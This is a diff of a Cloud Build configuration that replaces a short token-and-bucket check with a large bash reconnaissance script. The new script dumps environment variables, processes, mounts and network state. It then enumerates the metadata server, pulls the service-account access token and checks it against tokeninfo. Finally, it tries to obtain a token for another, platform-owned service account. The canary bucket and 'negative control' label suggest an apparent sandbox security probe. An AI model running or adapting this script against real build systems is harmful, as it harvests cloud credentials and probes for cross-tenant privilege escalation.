@@ -1,17 +1,16 @@
-steps:
-  - name: 'gcr.io/cloud-builders/gcloud'
-    entrypoint: bash
-    args:
-      - -c
-      - |
-        set -x
-        echo "== metadata identity =="
-        curl -s -H "Metadata-Flavor: Google" http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/email; echo
-        TOK=$(curl -s -H "Metadata-Flavor: Google" http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token | sed -n 's/.*"access_token":"\([^"]*\)".*/\1/p')
-        echo "== token chars: ${#TOK} =="
-        echo "== canary bucket write =="
-        curl -s -o /dev/null -w "bucket_http=%{http_code}\n" -H "Authorization: Bearer $TOK" \
-          "https://storage.googleapis.com/storage/v1/b/blume-lab-high-canary/o?maxResults=1"
-serviceAccount: 'projects/project-ed1ba462-a6e8-4f5f-a0b/serviceAccounts/lab-high@project-ed1ba462-a6e8-4f5f-a0b.iam.gserviceaccount.com'
-options:
-  logging: CLOUD_LOGGING_ONLY
+{
+ "steps": [
+  {
+   "name": "us-central1-docker.pkg.dev/cd-image-prod/cd-image/cd@sha256:dfd9ab0dd06f8eff34d23f622b9a3b36774d900c04972c91a561401d2360e8f3",
+   "entrypoint": "bash",
+   "args": [
+    "-c",
+    "#!/bin/bash\nset -u\necho \"=== CB MAP1 2026-12-15 START ===\"\necho \"IDENTITY:\"\nid\necho \"HOSTNAME: $(hostname)\"\necho \"UNAME: $(uname -a)\"\necho \"OS: $(cat /etc/os-release 2>/dev/null | tr '\\n' ' ')\"\necho \"=== ENV ===\"\nenv | sort | sed 's/^/ENV: /'\necho \"=== CMDLINE/PROC1 ===\"\ntr '\\0' ' ' < /proc/1/cmdline; echo\necho \"=== MOUNTS ===\"\nmount 2>&1 | head -80\necho \"=== DOCKER SOCK ===\"\nls -la /var/run/docker.sock /run/docker.sock 2>&1\necho \"WHICH:\"\nfor b in docker curl wget python3 jq ss ip nc busybox gcloud; do command -v $b 2>&1 | sed \"s/^/BIN: /\"; done\necho \"=== DIRS ===\"\nls -la / /workspace /builder /builder/home /cloudbuild /root /home 2>&1 | head -150\necho \"=== PROC LIST ===\"\nps auxww 2>&1 | head -40\necho \"=== RESOLV ===\"\ncat /etc/resolv.conf 2>&1\necho \"--- getent metadata.google.internal\"\ngetent hosts metadata.google.internal 2>&1\necho \"--- hostname -i\"\nhostname -i 2>&1\necho \"=== NET ===\"\nip addr 2>&1 | head -50\nip route 2>&1 | head -20\necho \"--- ss -lntup\"\nss -lntup 2>&1 | head -50\necho \"--- /proc/net/unix\"\ncat /proc/net/unix 2>&1 | head -50\necho \"--- /proc/net/tcp\"\ncat /proc/net/tcp 2>&1 | head -30\necho \"=== METADATA ENUM (metadata.google.internal) ===\"\nfor p in \"\" \"instance/\" \"instance/id\" \"instance/name\" \"instance/hostname\" \"instance/zone\" \"instance/attributes/\" \"instance/attributes/?recursive=true\" \"instance/service-accounts/\" \"instance/service-accounts/default/\" \"instance/service-accounts/default/email\" \"instance/service-accounts/default/scopes\" \"project/project-id\" \"project/numeric-project-id\" \"identity\"; do\n  echo \"--- MD GET /computeMetadata/v1/$p\"\n  curl -sS -m 5 -H \"Metadata-Flavor: Google\" \"http://metadata.google.internal/computeMetadata/v1/$p\" 2>&1 | head -c 4000\n  echo\ndone\necho \"--- MD GET 169.254.169.254 token (one request)\"\ncurl -sS -m 5 -H \"Metadata-Flavor: Google\" \"http://169.254.169.254/computeMetadata/v1/instance/service-accounts/default/email\" 2>&1 | head -c 500\necho\necho \"--- MD TOKEN\"\nTOK=$(curl -sS -m 5 -H \"Metadata-Flavor: Google\" \"http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token\" 2>/dev/null)\necho \"TOKEN_JSON_LEN=${#TOK}\"\nACCESS=$(printf '%s' \"$TOK\" | sed -n 's/.*\"access_token\":\"\\([^\"]*\\)\".*/\\1/p')\necho \"ACCESS_LEN=${#ACCESS}\"\necho \"--- MD TOKENINFO (identity of the token above)\"\nif [ -n \"$ACCESS\" ]; then\n  curl -sS -m 10 \"https://oauth2.googleapis.com/tokeninfo?access_token=$ACCESS\" 2>&1 | head -c 2000\n  echo\nfi\necho \"--- MD OTHER SA token probe (negative control)\"\ncurl -sS -m 5 -o /dev/null -w \"HTTP %{http_code}\\n\" -H \"Metadata-Flavor: Google\" \"http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/cloudbuild-untrusted@gcb-prod-default-pool-global.iam.gserviceaccount.com/token\" 2>&1\ncurl -sS -m 5 -H \"Metadata-Flavor: Google\" \"http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/cloudbuild-untrusted@gcb-prod-default-pool-global.iam.gserviceaccount.com/token\" 2>&1 | head -c 300\necho\necho \"=== CB MAP1 2026-12-15 END ===\"\n"
+   ]
+  }
+ ],
+ "options": {
+  "logging": "CLOUD_LOGGING_ONLY"
+ },
+ "timeout": "600s"
+}
